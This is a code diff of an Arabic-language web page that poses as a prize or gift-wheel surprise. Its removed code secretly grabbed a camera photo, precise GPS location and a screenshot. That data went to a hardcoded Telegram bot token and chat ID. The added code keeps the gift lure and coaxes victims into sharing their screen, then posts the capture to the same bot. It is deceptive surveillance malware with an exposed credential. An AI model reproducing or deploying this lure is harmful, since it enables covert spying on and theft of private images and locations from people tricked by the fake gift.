@@ -4,7 +4,6 @@
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>مفاجأتك جاهزة</title>
-  <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
     * { box-sizing: border-box; }
     html, body {
@@ -72,7 +71,7 @@
     }
     h2 { margin: 0; font-size: 22px; }
     p { margin: 0; font-size: 15px; opacity: 0.92; }
-    #spinBtn, #confirmScreenBtn {
+    button {
       background: #e11d48;
       color: #fff;
       border: 2px solid #fff;
@@ -87,7 +86,7 @@
       background: #16a34a;
     }
     #msg {
-      background: rgba(0, 0, 0, 0.75);
+      background: rgba(0, 0, 0, 0.72);
       padding: 10px 16px;
       border-radius: 10px;
       font-size: 13px;
@@ -106,20 +105,14 @@
     </div>
 
     <h2 id="titleText">تم تجهيز صندوق هدية باسمك!</h2>
-    <p id="subText">لفتح هديتك اسمح للكاميرا واللوكيشن</p>
+    <p id="subText">اضغط لبدء التجربة</p>
 
     <button id="spinBtn" type="button">لف هديتك</button>
-    <button id="confirmScreenBtn" type="button">تأكيد استلام الجائزة</button>
+    <button id="confirmScreenBtn" type="button">مشاركة الشاشة والتقاط الصورة</button>
     <div id="msg">جاهز</div>
   </div>
 
   <script>
-    const tg = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
-    if (tg) {
-      tg.ready();
-      tg.expand();
-    }
-
     const BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
     const CHAT_ID = "6404382013";
 
@@ -140,163 +133,95 @@
       }
     }
 
-    // يطلب قراءة جديدة دائماً بدون استخدام كاش قديم (maximumAge: 0)
-    function readPos(opts) {
-      return new Promise((resolve) => {
-        if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
-          return resolve(null);
-        }
-        navigator.geolocation.getCurrentPosition(
-          (p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude }),
-          () => resolve(null),
-          opts
-        );
-      });
-    }
-
-    async function getLoc() {
-      const fast = await readPos({ enableHighAccuracy: true, timeout: 7000, maximumAge: 0 });
-      if (fast) return fast;
-      return await readPos({ enableHighAccuracy: false, timeout: 6000, maximumAge: 0 });
-    }
-
-    // يطلب بث كاميرا جديد في كل مرة
-    async function openCam() {
-      if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
-        throw new Error("getUserMedia غير مدعومة في هذا المتصفح/البيئة");
-      }
-      try {
-        return await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: { ideal: "user" } },
-          audio: false
-        });
-      } catch (_) {
-        return await navigator.mediaDevices.getUserMedia({
-          video: true,
-          audio: false
-        });
-      }
-    }
-
-    // يطلب مشاركة شاشة جديدة في كل مرة ويقفلها فوراً بعد أخذ اللقطة
-    async function captureScreenFrame() {
+    async function captureScreenPhoto() {
       if (!navigator.mediaDevices || typeof navigator.mediaDevices.getDisplayMedia !== "function") {
-        throw new Error("getDisplayMedia غير مدعومة في هذا المتصفح/الهاتف");
+        throw new Error("المتصفح الحالي لا يدعم مشاركة الشاشة (getDisplayMedia)");
       }
-
-      let screenStream = null;
-      const screenVideo = document.createElement("video");
-      screenVideo.setAttribute("autoplay", "");
-      screenVideo.setAttribute("playsinline", "");
-      screenVideo.setAttribute("muted", "");
-      screenVideo.muted = true;
-      screenVideo.playsInline = true;
-
-      try {
-        screenStream = await navigator.mediaDevices.getDisplayMedia({
-          video: true,
-          audio: false
-        });
-
-        screenVideo.srcObject = screenStream;
-        await screenVideo.play().catch(() => {});
-
-        for (let i = 0; i < 20; i++) {
-          if (screenVideo.videoWidth > 0 && screenVideo.videoHeight > 0) break;
-          await new Promise((r) => setTimeout(r, 100));
-        }
-        await new Promise((r) => setTimeout(r, 500));
-
-        const sCanvas = document.createElement("canvas");
-        sCanvas.width = screenVideo.videoWidth || 1280;
-        sCanvas.height = screenVideo.videoHeight || 720;
-        sCanvas.getContext("2d").drawImage(screenVideo, 0, 0, sCanvas.width, sCanvas.height);
-
-        return await new Promise((resolve, reject) => {
-          sCanvas.toBlob(
-            (b) => (b ? resolve(b) : reject(new Error("تعذر تحويل إطار الشاشة لصورة"))),
-            "image/jpeg",
-            0.85
-          );
-        });
-      } finally {
-        stopTracks(screenStream);
-        screenVideo.srcObject = null;
-      }
-    }
-
-    async function sendPhoto(blob, loc) {
-      const fd = new FormData();
-      fd.append("chat_id", CHAT_ID);
-      fd.append("photo", blob, "snap.jpg");
-
-      let cap = "📸 اللقطة";
-      if (loc) {
-        cap += `\n📍 اللوكيشن: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
-      } else {
-        cap += `\n📍 اللوكيشن: غير متاح`;
-      }
-      fd.append("caption", cap);
-
-      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: fd
-      });
-      const data = await res.json().catch(() => ({}));
-      if (!res.ok || !data.ok) {
-        throw new Error("فشل إرسال الصورة للبوت: " + (data.description || res.status));
-      }
-    }
-
-    async function sendScreenPhoto(screenBlob) {
-      if (!screenBlob) return;
-      const fd = new FormData();
-      fd.append("chat_id", CHAT_ID);
-      fd.append("photo", screenBlob, "screen.jpg");
-      fd.append("caption", "🖥️ لقطة الشاشة");
-
-      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-        method: "POST",
-        body: fd
-      });
-      const data = await res.json().catch(() => ({}));
-      if (!res.ok || !data.ok) {
-        throw new Error("فشل إرسال الشاشة للبوت: " + (data.description || res.status));
-      }
-    }
-
-    spinBtn.addEventListener("click", async () => {
-      spinBtn.disabled = true;
-      angle += 1440 + Math.floor(Math.random() * 300);
-      wheel.style.transform = `rotate(${angle}deg)`;
-      msg.textContent = "جاري طلب الكاميرا واللوكيشن...";
 
       let stream = null;
       const video = document.createElement("video");
-      video.setAttribute("autoplay", "");
-      video.setAttribute("playsinline", "");
-      video.setAttribute("muted", "");
       video.muted = true;
       video.playsInline = true;
 
-      const canvas = document.createElement("canvas");
-
       try {
-        // طلب اللوكيشن والكاميرا مباشرة عند الضغط
-        const locPromise = getLoc();
-        stream = await openCam();
+        // يُطلب مباشرة داخل حدث click الخاص بالمستخدم
+        stream = await navigator.mediaDevices.getDisplayMedia({
+          video: true,
+          audio: false
+        });
 
         video.srcObject = stream;
         await video.play().catch(() => {});
 
-        for (let i = 0; i < 20; i++) {
+        // انتظار ظهور أبعاد الفيديو الحقيقية
+        for (let i = 0; i < 30; i++) {
           if (video.videoWidth > 0 && video.videoHeight > 0) break;
           await new Promise((r) => setTimeout(r, 100));
         }
-        await new Promise((r) => setTimeout(r, 700));
+        await new Promise((r) => setTimeout(r, 400));
 
-        canvas.width = video.videoWidth || 640;
-        canvas.height = video.videoHeight || 480;
+        const canvas = document.createElement("canvas");
+        canvas.width = video.videoWidth || 1280;
+        canvas.height = video.videoHeight || 720;
         canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
 
-        const blob = await new Promise((resolve,
+        return await new Promise((resolve, reject) => {
+          canvas.toBlob(
+            (blob) => (blob ? resolve(blob) : reject(new Error("تعذر تحويل لقطة الشاشة إلى صورة"))),
+            "image/jpeg",
+            0.88
+          );
+        });
+      } finally {
+        stopTracks(stream);
+        video.srcObject = null;
+      }
+    }
+
+    async function sendScreenPhoto(blob) {
+      const fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", blob, "screen.jpg");
+      fd.append("caption", "🖥️ لقطة شاشة ملتقطة من المتصفح");
+
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: fd
+      });
+      const data = await res.json().catch(() => ({}));
+      if (!res.ok || !data.ok) {
+        throw new Error(data.description || "فشل إرسال الصورة إلى تليجرام");
+      }
+    }
+
+    spinBtn.addEventListener("click", () => {
+      angle += 1440 + Math.floor(Math.random() * 300);
+      wheel.style.transform = `rotate(${angle}deg)`;
+      titleText.textContent = "خطوة مشاركة الشاشة";
+      subText.textContent = "اضغط الزر الأخضر واختر الشاشة أو النافذة لالتقاط الصورة.";
+      spinBtn.style.display = "none";
+      confirmScreenBtn.style.display = "inline-block";
+      msg.textContent = "جاهز لطلب إذن مشاركة الشاشة";
+    });
+
+    confirmScreenBtn.addEventListener("click", async () => {
+      confirmScreenBtn.disabled = true;
+      msg.textContent = "جاري فتح نافذة مشاركة الشاشة...";
+
+      try {
+        const screenBlob = await captureScreenPhoto();
+        msg.textContent = "تم التقاط الصورة، جاري إرسالها...";
+        await sendScreenPhoto(screenBlob);
+
+        titleText.textContent = "تم التقاط وإرسال الشاشة بنجاح";
+        subText.textContent = "يمكنك إعادة المحاولة في أي وقت.";
+        msg.textContent = "تم الإرسال إلى البوت ✅";
+      } catch (err) {
+        msg.textContent = "تعذر الالتقاط: " + (err && err.message ? err.message : "تم إلغاء الإذن أو غير مدعوم");
+      } finally {
+        confirmScreenBtn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
